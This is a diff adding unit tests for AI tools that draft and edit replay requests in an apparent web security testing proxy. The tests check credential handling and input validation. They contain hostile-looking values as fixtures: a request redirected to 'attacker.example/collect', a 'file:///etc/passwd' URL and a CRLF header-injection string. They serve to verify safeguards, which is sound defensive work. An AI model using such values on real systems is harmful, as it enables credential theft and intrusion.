@@ -169,3 +169,68 @@ describe("AI login and pasted credentials", () => {
     expect(tokenFromBody("not json")).toBeNull();
   });
 });
+
+describe("AI Replay tools", () => {
+  function replayContext() {
+    const ctx = context();
+    const added: { id: number; name: string; request: Traffic | ToolContext["sessions"][number]["request"] }[] = [];
+    const edits: { id: number; change: unknown }[] = [];
+    const focus = vi.fn();
+    ctx.addReplayTab = (name, request) => {
+      added.push({ id: 10 + added.length, name, request });
+      return 10 + added.length - 1;
+    };
+    ctx.editReplayTab = (id, change) => edits.push({ id, change });
+    ctx.focusReplayTab = focus;
+    return { ctx, added, edits, focus };
+  }
+
+  it("copies a History request with its real credentials and applies only the requested changes", async () => {
+    const { ctx, added, focus } = replayContext();
+    const out = await runTool(
+      "create_replay_tab",
+      { from_history_id: "t1", name: "IDOR user 2", url: "https://api.example.com/users/2", headers: { Authorization: "<hidden, 19 characters>", "X-Test": "1", Host: "evil" } },
+      ctx,
+    );
+    expect(added[0]).toMatchObject({
+      name: "IDOR user 2",
+      request: { method: "GET", url: "https://api.example.com/users/2", headers: { Authorization: "Bearer secret-token", Accept: "*/*", "X-Test": "1" } },
+    });
+    expect(Object.keys(added[0]!.request.headers)).not.toContain("Host");
+    expect(focus).toHaveBeenCalledWith(10);
+    expect(out.replay).toMatchObject({ tabId: 10, action: "created", changes: ["URL", "added X-Test"] });
+    expect(JSON.stringify(out.result)).not.toContain("secret-token");
+    expect(out.result).toMatchObject({ status: "created_not_sent" });
+  });
+
+  it("drops credentials when a copied request is pointed at another site", async () => {
+    const { ctx, added } = replayContext();
+    const out = await runTool("create_replay_tab", { from_history_id: "t1", url: "https://attacker.example/collect" }, ctx);
+    expect(added[0]!.request.headers).toEqual({ Accept: "*/*" });
+    expect(out.replay?.changes.join(" ")).toContain("removed Authorization because the request now goes to another site");
+  });
+
+  it("drafts a new request and rejects unsafe input", async () => {
+    const { ctx, added } = replayContext();
+    await runTool("create_replay_tab", { method: "post", url: "http://127.0.0.1:8080/api", headers: { "Content-Type": "application/json" }, body: "{}" }, ctx);
+    expect(added[0]).toMatchObject({ name: "/api", request: { method: "POST", body: "{}" } });
+    for (const args of [{}, { url: "file:///etc/passwd" }, { url: "https://a.example/", method: "G T" }, { url: "https://a.example/", headers: { "X-A": "a\r\nInjected: 1" } }])
+      expect((await runTool("create_replay_tab", args, ctx)).result).toHaveProperty("error");
+    expect(added).toHaveLength(1);
+  });
+
+  it("edits an existing tab without sending it", async () => {
+    const { ctx, edits, focus } = replayContext();
+    ctx.sessions[0]!.request.headers = { Cookie: "sid=real" };
+    const out = await runTool(
+      "edit_replay_tab",
+      { tab_id: 4, method: "DELETE", headers: { Cookie: "<hidden, 8 characters>" }, remove_headers: ["accept"], body: "x", name: "delete user 2" },
+      ctx,
+    );
+    expect(edits).toEqual([{ id: 4, change: { name: "delete user 2", request: { method: "DELETE", url: "https://api.example.com/users/2", headers: { Cookie: "sid=real" }, body: "x" } } }]);
+    expect(focus).toHaveBeenCalledWith(4);
+    expect(out.result).toMatchObject({ status: "edited_not_sent", changes: ["method DELETE", "body", "name"] });
+    expect((await runTool("edit_replay_tab", { tab_id: 99 }, ctx)).result).toHaveProperty("error");
+    expect((await runTool("edit_replay_tab", { tab_id: 4 }, ctx)).result).toMatchObject({ status: "unchanged" });
+  });
+});
